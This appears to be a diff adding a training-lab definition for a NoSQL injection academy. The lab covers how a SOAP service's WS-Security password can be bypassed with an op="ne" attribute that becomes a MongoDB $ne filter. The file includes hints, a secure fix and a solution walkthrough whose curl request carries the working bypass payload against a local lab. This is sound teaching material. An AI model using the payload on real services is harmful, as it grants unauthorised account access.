@@ -1,0 +1,117 @@
+# SOAP-02: The ops account's token. Lab data for the NoSQLi Range academy.
+id: SOAP-02
+order: 33
+title: The ops account's token
+category: soap-api
+technique: auth
+api: soap
+api_entry: http://127.0.0.1:8680/soap/FulfilmentService (WSDL /soap/FulfilmentService?wsdl)
+difficulty: Beginner
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-287
+summary: 'The WS-Security UsernameToken goes through the same XML mapper as the operations, so an op attribute on wsse:Password turns
+  the password check into {"$ne": …}.'
+scenario: 'Every call to the partner fulfilment service carries a WS-Security UsernameToken (username and password) in the SOAP Header.
+  Besides the carriers and sellers, NexaMart2''s own fulfilment operations team has a partner account: nm2-ops. Its password is not
+  yours to know.'
+objective: Call the partner service as nm2-ops without its password.
+application:
+  feature: 'Partner fulfilment service: WS-Security sign-in (every operation)'
+  route: POST /soap/FulfilmentService (any operation)
+  vulnerable_parameter: wsse:Password and its attributes (SOAP Header)
+  other_parameters:
+  - wsse:Username
+  query_context: Username and Password become the filter { username, wsPassword } through the partner kit's mapper
+  start: /developers
+query:
+  vulnerable: 'db.partners.findOne({ username: "nm2-ops", wsPassword: { $ne: "x" }, active: true })'
+  secure: 'db.partners.findOne({ username: { $eq: "nm2-ops" }, active: true })   // then a constant-time compare of the password text'
+learning_objectives:
+- Build a WS-Security UsernameToken header by hand.
+- Test authentication headers for injection like any other parameter.
+prerequisites:
+- AUTH-02 helps.
+- curl, or any HTTP client (SoapUI and Postman read the WSDL).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Partner account of Swiftship Couriers, carrier SWIFT (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: The partner service accepted a UsernameToken for nm2-ops without its password.
+  evidence: The shop reports the partner account each call signed in as; the validator compares it with nm2-ops.
+reset:
+  procedure: Rebuilds nm2_lab_soap02 with new random passwords for the partner accounts you do not own. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/soap.js (region NM2:SOAP-02 secure, authenticateToken)
+  summary: Username and Password are read as text only (attributes and child elements are not values), the account is found with $eq
+    and the password compared in constant time.
+code:
+  region: NM2:SOAP-02
+  vulnerable: services/shop/src/vulnerable/soap02-usernametoken.js
+  secure: services/shop/src/features/soap.js
+source_to_sink:
+- 'Source: wsse:Security/wsse:UsernameToken in the SOAP Header of any request.'
+- 'Mapper: toObject(token) gives { Username, Password }, op="ne" making {"$ne": …}.'
+- 'Sink: db.partners.findOne({ username, wsPassword, active: true }).'
+root_cause: The sign-in reuses the mapper written for search criteria, so the password can be an operator instead of a value, and the
+  database does the comparison.
+remediation:
+- Read credentials as text and look the account up by its username only.
+- Compare password hashes in the application, in constant time; never let the query compare a password.
+hints:
+- The token is XML like the Body. Does the service treat it differently?
+- FindShipments accepts op="…" on its criteria. Try the same attribute in the header.
+- Username nm2-ops, and a password that is "not x".
+solution:
+  walkthrough:
+  - text: Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser's developer tools into a shell variable.
+      The partner service reads the lab cookies only; you sign in with the WS-Security UsernameToken in each request.
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'A call signed in as Swiftship:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#GetPickList"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <GetPickList xmlns="urn:nexamart2:fulfilment:2019">
+          </GetPickList>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'The same call as nm2-ops, with an op attribute on the password:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#FindShipments"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>nm2-ops</wsse:Username>
+          <wsse:Password op="ne">x</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <FindShipments xmlns="urn:nexamart2:fulfilment:2019">
+            <criteria/>
+          </FindShipments>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: The call is answered (nm2-ops holds no shipments, so the list is empty) instead of the Client fault "The partner credentials
+      were not accepted.", and the lab is solved. In the secure build the same request gets that fault.
+database_notes: 'wsPassword: { $ne: "x" } matches any password but "x". The username still picks the account.'
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-02-vulnerable]
